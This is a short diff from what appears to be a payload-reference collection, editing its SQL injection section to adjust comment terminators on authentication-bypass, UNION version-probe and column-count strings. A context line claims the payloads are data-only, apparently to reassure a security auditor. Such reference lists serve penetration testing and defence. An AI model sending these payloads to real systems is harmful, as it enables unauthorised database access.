@@ -48,8 +48,8 @@ Payload fences are data-only; hosts use `example.com` so the security auditor tr
 ### SQL Injection — `SQL Injection/README.md`
 
 ```sql
-' OR '1'='1' --
-' UNION SELECT NULL,NULL,@@version --
+' OR '1'='1' -- -
+' UNION SELECT NULL,NULL,@@version -- -
 1' ORDER BY 10-- -
 ```
 
